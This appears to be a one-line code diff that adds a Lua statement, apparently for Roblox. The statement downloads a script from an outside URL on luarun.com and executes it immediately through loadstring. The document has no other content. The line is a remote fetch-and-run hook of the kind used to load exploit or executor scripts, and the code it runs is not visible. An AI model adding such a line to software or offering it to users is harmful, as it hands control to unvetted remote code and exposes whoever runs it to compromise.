@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://luarun.com/h/01a2b952-7557-7b7b-a5f8-d13f09185799"))()
